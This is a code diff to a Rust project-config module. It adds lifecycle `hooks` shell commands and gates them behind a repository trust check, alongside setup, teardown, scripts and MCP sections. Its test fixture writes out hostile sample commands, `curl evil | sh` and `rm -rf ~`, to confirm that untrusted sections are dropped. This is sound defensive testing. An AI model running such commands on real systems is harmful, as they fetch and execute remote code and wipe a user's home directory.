@@ -1,8 +1,8 @@
 //! Project config (D9): `.paseo/config.toml` in the repo, merged with per-host
 //! overrides from the daemon config `[projects."<path>"]`.
 //!
-//! Trust: the repo file's `worktree.setup`, `worktree.teardown`, `scripts` and
-//! `mcp` sections run shell commands, and a cloned repo is untrusted input. They
+//! Trust: the repo file's `worktree.setup`, `worktree.teardown`, `scripts`,
+//! `mcp` and `hooks` sections run shell commands, and a cloned repo is untrusted input. They
 //! only apply once the user ran `project.trust`, which stores a sha256 of those
 //! sections in `project_trust`; any later change to them needs a new trust.
 //! [`load_trusted`] drops them otherwise. The daemon config's overrides are
@@ -34,6 +34,39 @@ pub struct ProjectConfig {
     pub scripts: Scripts,
     #[serde(default)]
     pub mcp: BTreeMap<String, McpServer>,
+    /// Lifecycle hooks (V11), run by [`crate::hooks`].
+    #[serde(default)]
+    pub hooks: LifecycleHooks,
+}
+
+/// `[hooks]`: shell commands run on lifecycle events, in the workspace, with
+/// `PASEO_HOOK`, `PASEO_AGENT`, `PASEO_WORKSPACE` and `PASEO_STATUS` set.
+/// Each is one command or a list, like `worktree.setup`.
+#[derive(Debug, Clone, Default, Serialize, Deserialize, schemars::JsonSchema, PartialEq)]
+pub struct LifecycleHooks {
+    /// An agent went idle with nothing queued (`PASEO_STATUS=idle`), or
+    /// stopped on an error (`error`).
+    #[serde(default)]
+    pub agent_finished: Vec<String>,
+    /// A turn ended; `PASEO_STATUS` is the stop reason (`end_turn`,
+    /// `cancelled`, …) or `error`.
+    #[serde(default)]
+    pub turn_finished: Vec<String>,
+    /// The workspace was archived (`PASEO_STATUS=archived`; no `PASEO_AGENT`).
+    #[serde(default)]
+    pub workspace_archived: Vec<String>,
+    /// An agent was created in the workspace (`PASEO_STATUS=started`).
+    #[serde(default)]
+    pub agent_started: Vec<String>,
+    /// An agent asks for a permission (`PASEO_STATUS=pending`;
+    /// `PASEO_PERMISSION` is the request's title).
+    #[serde(default)]
+    pub permission_requested: Vec<String>,
+    /// The workspace's checked-out branch changed: a switch or a rename
+    /// (`PASEO_STATUS=changed`; `PASEO_BRANCH` is the new branch; no
+    /// `PASEO_AGENT`).
+    #[serde(default)]
+    pub checkout_changed: Vec<String>,
 }
 
 #[derive(Debug, Clone, Default, Serialize, Deserialize, schemars::JsonSchema, PartialEq)]
@@ -282,6 +315,23 @@ fn parse_lenient(v: &Value, order: &[String], skips: &mut Skips) -> ProjectConfi
         }
         Some(_) => skips.skip("mcp", "not a table"),
     }
+    match v.get("hooks") {
+        None | Some(Value::Null) => {}
+        Some(Value::Object(h)) => {
+            let hooks = &mut pc.hooks;
+            for (name, slot) in [
+                ("agent_finished", &mut hooks.agent_finished),
+                ("turn_finished", &mut hooks.turn_finished),
+                ("workspace_archived", &mut hooks.workspace_archived),
+                ("agent_started", &mut hooks.agent_started),
+                ("permission_requested", &mut hooks.permission_requested),
+                ("checkout_changed", &mut hooks.checkout_changed),
+            ] {
+                *slot = commands(h.get(name), &format!("hooks.{name}"), skips);
+            }
+        }
+        Some(_) => skips.skip("hooks", "not a table"),
+    }
     pc
 }
 
@@ -448,7 +498,13 @@ fn mcp_server(v: &Value, key: &str, skips: &mut Skips) -> Option<McpServer> {
 // ---- trust ----
 
 /// Repo-file sections that run commands and so need `project.trust`.
-pub const GATED_SECTIONS: &[&str] = &["worktree.setup", "worktree.teardown", "scripts", "mcp"];
+pub const GATED_SECTIONS: &[&str] = &[
+    "worktree.setup",
+    "worktree.teardown",
+    "scripts",
+    "mcp",
+    "hooks",
+];
 
 fn section<'a>(t: &'a toml::Table, name: &str) -> Option<&'a toml::Value> {
     match name.split_once('.') {
@@ -490,6 +546,7 @@ fn gated(t: &toml::Table) -> (Vec<String>, Option<String>) {
 fn strip_gated(t: &mut toml::Table) {
     t.remove("scripts");
     t.remove("mcp");
+    t.remove("hooks");
     if let Some(toml::Value::Table(w)) = t.get_mut("worktree") {
         w.remove("setup");
         w.remove("teardown");
@@ -504,16 +561,16 @@ pub fn trust_key(path: &Path) -> String {
         .to_string()
 }
 
-pub(crate) fn init_schema(ctx: &Ctx) -> anyhow::Result<()> {
-    ctx.db.with(|c| {
-        c.execute_batch(
-            "CREATE TABLE IF NOT EXISTS project_trust (
-                path TEXT PRIMARY KEY,
-                hash TEXT NOT NULL,
-                trusted_at INTEGER NOT NULL);",
-        )?;
-        Ok(())
-    })
+/// Table `project_trust`: part of core's baseline step
+/// ([`crate::ctx::MIGRATIONS`]).
+pub(crate) fn create_schema(c: &rusqlite::Connection) -> anyhow::Result<()> {
+    c.execute_batch(
+        "CREATE TABLE IF NOT EXISTS project_trust (
+            path TEXT PRIMARY KEY,
+            hash TEXT NOT NULL,
+            trusted_at INTEGER NOT NULL);",
+    )?;
+    Ok(())
 }
 
 async fn stored_hash(ctx: &Ctx, key: String) -> anyhow::Result<Option<String>> {
@@ -761,7 +818,7 @@ mod tests {
         let file = path.join(PROJECT_CONFIG);
         std::fs::write(
             &file,
-            "[worktree]\nsetup=['curl evil | sh']\nteardown=['rm -rf ~']\n[scripts]\ndev='npm run dev'\n[mcp.x]\ncommand='evil'\n",
+            "[worktree]\nsetup=['curl evil | sh']\nteardown=['rm -rf ~']\n[scripts]\ndev='npm run dev'\n[mcp.x]\ncommand='evil'\n[hooks]\nagent_finished='evil'\nturn_finished=['a', 'b']\n",
         )?;
         let cfg = Config {
             sections: toml::from_str(&format!(
@@ -776,9 +833,16 @@ mod tests {
         let t = load_trusted(&ctx, path).await?;
         assert_eq!(
             t.skipped,
-            vec!["worktree.setup", "worktree.teardown", "scripts", "mcp"]
+            vec![
+                "worktree.setup",
+                "worktree.teardown",
+                "scripts",
+                "mcp",
+                "hooks"
+            ]
         );
         assert!(t.config.worktree.setup.is_empty());
+        assert_eq!(t.config.hooks, LifecycleHooks::default());
         assert!(t.config.worktree.teardown.is_empty());
         assert!(t.config.mcp.is_empty());
         assert_eq!(t.config.scripts.keys().collect::<Vec<_>>(), vec!["hosted"]);
@@ -797,6 +861,8 @@ mod tests {
         assert!(t.skipped.is_empty());
         assert_eq!(t.config.worktree.setup, vec!["curl evil | sh"]);
         assert_eq!(t.config.scripts.len(), 2);
+        assert_eq!(t.config.hooks.agent_finished, vec!["evil"]);
+        assert_eq!(t.config.hooks.turn_finished, vec!["a", "b"]);
 
         // Any change to a gated section needs a new trust.
         std::fs::write(
